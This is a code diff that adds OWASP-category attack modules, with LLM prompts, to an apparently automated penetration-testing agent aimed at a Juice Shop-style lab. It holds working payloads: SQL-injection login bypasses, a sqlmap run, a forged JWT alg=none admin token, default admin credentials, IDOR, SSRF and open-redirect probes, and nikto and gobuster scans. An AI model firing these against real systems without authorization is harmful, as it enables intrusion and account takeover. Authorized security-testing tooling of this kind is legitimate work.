@@ -403,3 +403,203 @@ class Reporte:
                  ruta: str | Path = "informe.md") -> dict:
         destino = self.guardar_informe(contexto["encargo_id"], ruta)
         return {"informe": str(destino)}
+
+
+# -- especialistas por clase OWASP (Fase 6) --------------------------------
+#
+# Cada clase tiene prompt propio y acciones base deterministas contra el
+# objetivo del contrato. Las acciones base usan solo argv de la lista
+# blanca del ejecutor sandbox; la puerta decide antes de ejecutar. Los
+# payloads van codificados en URL para no usar metacaracteres de shell.
+
+def _base_url(host: str, puerto: int | None) -> str:
+    puerto = puerto or 80
+    esquema = "https" if puerto == 443 else "http"
+    return f"{esquema}://{host}:{puerto}"
+
+
+def _curl(url: str, *extra: str) -> list[str]:
+    return ["curl", "-s", "-i", "--max-time", "10", *extra, url]
+
+
+# JWT alg=none de prueba (cabecera/payload/sin firma), solo para
+# comprobar si el blanco lo acepta; no es una credencial real.
+_JWT_ALG_NONE = (
+    "eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0."
+    "eyJkYXRhIjp7ImlkIjoxLCJyb2xlIjoiYWRtaW4ifX0.")
+
+
+class EspecialistaOWASP:
+    """Especialista de una clase OWASP con prompt y acciones base."""
+
+    clave = "generico"
+    nombre = "Genérico"
+    cwe = None
+    prompt = ""
+
+    def acciones_base(self, host: str,
+                      puerto: int | None) -> list[list[str]]:
+        raise NotImplementedError
+
+
+class Inyeccion(EspecialistaOWASP):
+    clave = "inyeccion"
+    nombre = "Inyección (SQL/NoSQL)"
+    cwe = "CWE-89"
+    prompt = (
+        "Especialista en inyección: prueba parámetros de búsqueda y "
+        "login con comillas, booleanos y UNION acotados, y sqlmap con "
+        "nivel/riesgo bajos. Sin volcado de datos: confirma la "
+        "inyección con banner/usuario actual como máximo.")
+
+    def acciones_base(self, host, puerto):
+        base = _base_url(host, puerto)
+        return [
+            _curl(f"{base}/rest/products/search?q=%27"),
+            _curl(f"{base}/search?q=%27"),
+            ["sqlmap", "-u",
+             f"{base}/rest/products/search?q=test",
+             "--batch", "--level", "2", "--risk", "1",
+             "--technique", "BEU", "--threads", "2",
+             "--timeout", "15", "--retries", "1", "--banner",
+             "--disable-coloring"],
+            _curl(f"{base}/rest/user/login", "-X", "POST",
+                  "-H", "Content-Type: application/json",
+                  "-d", '{"email":"\' OR 1=1--","password":"x"}'),
+        ]
+
+
+class XSS(EspecialistaOWASP):
+    clave = "xss"
+    nombre = "XSS"
+    cwe = "CWE-79"
+    prompt = (
+        "Especialista en XSS: refleja marcadores únicos codificados en "
+        "búsqueda y parámetros, revisa si vuelven sin codificar y si "
+        "faltan cabeceras CSP/X-Content-Type-Options. Sin robar "
+        "sesiones: marcador inocuo y evidencia de reflexión.")
+
+    def acciones_base(self, host, puerto):
+        base = _base_url(host, puerto)
+        marcador = "%3Coptimus-xss-7f3a%3E"
+        return [
+            _curl(f"{base}/search?q={marcador}"),
+            _curl(f"{base}/rest/products/search?q={marcador}"),
+            _curl(f"{base}/", "-I"),
+        ]
+
+
+class AutenticacionJWT(EspecialistaOWASP):
+    clave = "autenticacion-jwt"
+    nombre = "Autenticación y JWT"
+    cwe = "CWE-287"
+    prompt = (
+        "Especialista en autenticación/JWT: credenciales por defecto "
+        "conocidas de laboratorio, JWT alg=none, tokens sin expiración "
+        "y endpoints de identidad sin sesión. Máximo unas pocas "
+        "credenciales documentadas, sin fuerza bruta.")
+
+    def acciones_base(self, host, puerto):
+        base = _base_url(host, puerto)
+        return [
+            _curl(f"{base}/rest/user/login", "-X", "POST",
+                  "-H", "Content-Type: application/json",
+                  "-d", '{"email":"admin@juice-sh.op",'
+                        '"password":"admin123"}'),
+            _curl(f"{base}/rest/user/whoami",
+                  "-H", f"Authorization: Bearer {_JWT_ALG_NONE}"),
+            _curl(f"{base}/api/Users",
+                  "-H", f"Authorization: Bearer {_JWT_ALG_NONE}"),
+            _curl(f"{base}/encryptionkeys/jwt.pub"),
+        ]
+
+
+class ControlAccesoIDOR(EspecialistaOWASP):
+    clave = "control-acceso-idor"
+    nombre = "Control de acceso e IDOR"
+    cwe = "CWE-862"
+    prompt = (
+        "Especialista en control de acceso: IDOR por id secuencial en "
+        "usuarios, cestas y direcciones, listados sin autenticación y "
+        "mass assignment en registro. Solo lectura salvo el registro "
+        "de prueba en laboratorio.")
+
+    def acciones_base(self, host, puerto):
+        base = _base_url(host, puerto)
+        return [
+            _curl(f"{base}/api/Users/1"),
+            _curl(f"{base}/api/Users/2"),
+            _curl(f"{base}/rest/basket/1"),
+            _curl(f"{base}/api/Addresss/1"),
+            _curl(f"{base}/rest/user/authentication-details"),
+        ]
+
+
+class ExposicionDatos(EspecialistaOWASP):
+    clave = "exposicion-datos"
+    nombre = "Exposición de datos y configuración"
+    cwe = "CWE-200"
+    prompt = (
+        "Especialista en exposición: robots, .git, .env, /ftp, "
+        "métricas, documentación de API y descubrimiento de rutas con "
+        "gobuster y la wordlist pequeña. Registra qué responde sin "
+        "autenticación, sin descargar bases completas.")
+
+    def acciones_base(self, host, puerto):
+        base = _base_url(host, puerto)
+        return [
+            _curl(f"{base}/robots.txt"),
+            _curl(f"{base}/.git/HEAD"),
+            _curl(f"{base}/ftp"),
+            _curl(f"{base}/metrics"),
+            ["gobuster", "dir", "-u", f"{base}/",
+             "-w", "/usr/share/optimus/wordlist.txt",
+             "-t", "5", "--timeout", "10s", "-q", "--no-error"],
+            ["whatweb", "-a", "3", "--no-errors", f"{base}/"],
+        ]
+
+
+class SSRFSubida(EspecialistaOWASP):
+    clave = "ssrf-subida"
+    nombre = "SSRF y subida de archivos"
+    cwe = "CWE-918"
+    prompt = (
+        "Especialista en SSRF/subida: importación de URL solo hacia el "
+        "propio objetivo del contrato (nunca a terceros ni a la nube), "
+        "redirect abierto con destino del propio blanco y superficie "
+        "de subida de archivos. Sin subir código ejecutable.")
+
+    def acciones_base(self, host, puerto):
+        base = _base_url(host, puerto)
+        return [
+            _curl(f"{base}/profile/image/url", "-X", "POST",
+                  "-H", "Content-Type: application/json",
+                  "-d", f'{{"imageUrl":"{base}/robots.txt"}}'),
+            _curl(f"{base}/redirect?to={base}/"),
+            _curl(f"{base}/file-upload"),
+        ]
+
+
+ESPECIALISTAS_OWASP: dict[str, EspecialistaOWASP] = {
+    clase.clave: clase() for clase in (
+        Inyeccion, XSS, AutenticacionJWT, ControlAccesoIDOR,
+        ExposicionDatos, SSRFSubida)
+}
+
+
+def acciones_recon_base(host: str,
+                        puerto: int | None) -> list[list[str]]:
+    """Acciones base de recon ampliadas (Fase 6)."""
+    base = _base_url(host, puerto)
+    nmap = ["nmap", "-sT", "-sV", "-Pn", "-n",
+            "--script", "http-title,http-headers,banner",
+            "--max-rate", "200"]
+    if puerto:
+        nmap += ["-p", str(puerto)]
+    return [
+        nmap + [host],
+        ["whatweb", "-a", "3", "--no-errors", f"{base}/"],
+        ["nikto", "-h", base, "-maxtime", "90s", "-timeout", "10",
+         "-nointeractive"],
+        _curl(f"{base}/", "-I"),
+    ]
